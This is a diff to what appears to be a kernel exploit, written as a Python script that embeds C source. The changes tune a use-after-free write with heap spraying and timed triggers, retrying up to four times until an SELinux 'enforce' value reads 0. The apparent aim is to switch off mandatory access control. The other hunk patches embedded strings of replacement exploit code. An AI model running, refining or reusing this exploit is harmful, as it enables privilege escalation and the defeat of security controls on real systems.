@@ -1773,18 +1773,23 @@ static int direct_uaf_write_ex("""
                  * node.  ncand == 1 keeps the old behavior. */
                 int ci = rep_n - 1 - (round % rep_n);
 
-                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
-                                       spread_ms);
-                spray_drain();
-                sleep_ms_exact(cur_delay);
-                if (write(go, "R", 1) == 1 &&
-                    read_full(st, &enf, sizeof(enf)) == 0) {
+                /* The AVC decision stays cached after the first denial, so a
+                 * later round may find no new node.  Retry the known node a
+                 * few times (upstream does 4) before giving up on it. */
+                for (int t = 0; t < 4 && !avc_ok; t++) {
+                    (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
+                                           spread_ms);
+                    spray_drain();
+                    sleep_ms_exact(cur_delay);
+                    if (write(go, "R", 1) != 1 ||
+                        read_full(st, &enf, sizeof(enf)) != 0)
+                        break;
                     printf("[timing] avc round=%d mode=%s delay=%d "
-                           "elapsed=%ldms try=1 enf=%u cand=%d\n",
+                           "elapsed=%ldms try=%d enf=%u cand=%d\n",
                            round + 1, avc_mode_name(cur_mode), cur_delay,
-                           now_ms() - g_uaf_trigger_ts_ms, enf, ci);
-                    printf("[*] avc: newest-cand[%d] enforce=%u\n",
-                           ci, enf);
+                           now_ms() - g_uaf_trigger_ts_ms, t + 1, enf, ci);
+                    printf("[*] avc: newest-cand[%d] try %d enforce=%u\n",
+                           ci, t + 1, enf);
                     if (enf == 0) avc_ok = 1;
                 }
             } else if (cur_mode == 1) {
@@ -2790,17 +2795,17 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
             "        }\n",
         ),
         (
-            "                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
-            "                                       spread_ms);\n"
-            "                spray_drain();\n"
-            "                sleep_ms_exact(cur_delay);\n",
-            "                if (direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
-            "                                     spread_ms) < 0) {\n"
-            "                    fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
-            "                    break;\n"
-            "                }\n"
-            "                spray_drain();\n"
-            "                sleep_ms_exact(cur_delay);\n",
+            "                    (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
+            "                                           spread_ms);\n"
+            "                    spray_drain();\n"
+            "                    sleep_ms_exact(cur_delay);\n",
+            "                    if (direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
+            "                                         spread_ms) < 0) {\n"
+            "                        fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
+            "                        break;\n"
+            "                    }\n"
+            "                    spray_drain();\n"
+            "                    sleep_ms_exact(cur_delay);\n",
         ),
         (
             "                for (int ci = 0; ci < rep_n; ci++) {\n"
